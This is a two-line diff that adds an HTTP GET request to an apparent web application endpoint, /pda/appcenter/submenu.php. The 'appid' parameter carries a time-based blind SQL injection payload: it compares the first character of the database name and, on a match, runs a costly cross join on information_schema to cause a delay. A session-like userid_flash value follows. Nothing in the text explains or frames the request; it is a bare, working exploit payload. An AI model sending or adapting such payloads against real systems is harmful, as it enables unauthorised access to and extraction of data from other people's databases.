@@ -1,0 +1,2 @@
+GET /pda/appcenter/submenu.php?appid=1%20and%20(substr(DATABASE(),1,1))=char(116)%20and%20(select%20count(*)%20from%20information_schema.columns%20A,information_schema.columns%20B)
+userid_flash=214eUQYFUgECBFQJVFcHCwADVlIOVAIDAgBUAlQJ HTTP/1.1
